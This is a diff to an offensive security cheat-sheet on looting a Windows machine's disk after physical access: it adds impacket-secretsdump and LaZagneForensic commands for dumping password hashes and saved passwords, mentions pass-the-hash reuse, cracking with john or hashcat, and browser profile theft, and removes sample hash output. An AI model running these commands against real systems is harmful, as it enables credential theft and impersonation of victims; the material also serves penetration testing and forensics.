@@ -36,8 +36,11 @@ In modern distributions, the OS is not actually closed at shutdown and the hard 
 
 ## Loot and pivoting
 ### Windows
-* Gather local and domain cached hashes with (https://github.com/Neohapsis/creddump7):
+* Gather local and domain cached hashes with secretsdump or creddump7 (https://github.com/Neohapsis/creddump7):
 ```
+# secretsdump : the best
+impacket-secretsdump -sam SAM -security SECURITY -system SYSTEM LOCAL
+
 # ./pwdump.py (for local hashes)
 usage: ./pwdump.py <system hive> <SAM hive>
 
@@ -46,10 +49,6 @@ usage: ./lsadump.py <system hive> <security hive> <true(vista/7)/false(XP)>
 
 # ./cachedump.py (for domain cached hashes)
 usage: ./cachedump.py <system hive> <security hive> <true(vista/7)/false(XP)>
-
-# ./cachedump.py /mnt/win/Windows/System32/config/SYSTEM /mnt/win/Windows/System32/config/SECURITY true |tee hashes
-nharpsis:6b29dfa157face3f3d8db489aec5cc12:acme:acme.local
-god:25bd785b8ff1b7fa3a9b9e069a5e7de7:acme:acme.local
 ```
   * Reuse local hashes through PTH technique with `psexec`, `crackmapexec`, ...   
   * Break the domain cached hashes with `john` or `hashcat`:
@@ -60,9 +59,9 @@ god:25bd785b8ff1b7fa3a9b9e069a5e7de7:acme:acme.local
 * Extract browser entire profile and reinject it in another instance under your control to browse as the victim (with its cookies, passwords, ...)  
 https://support.mozilla.org/en-US/kb/back-and-restore-information-firefox-profiles  
 https://hellboundbloggers.com/backup-restore-google-chrome-profile/50609/  
-* Extract saved Wifi passphrase
-``` diff
-- Contribution needed
+* Extract saved Wifi passphrase and passwords through lazagne-forensic
+```
+laZagneForensic.py all -local /mnt
 ```
 
 
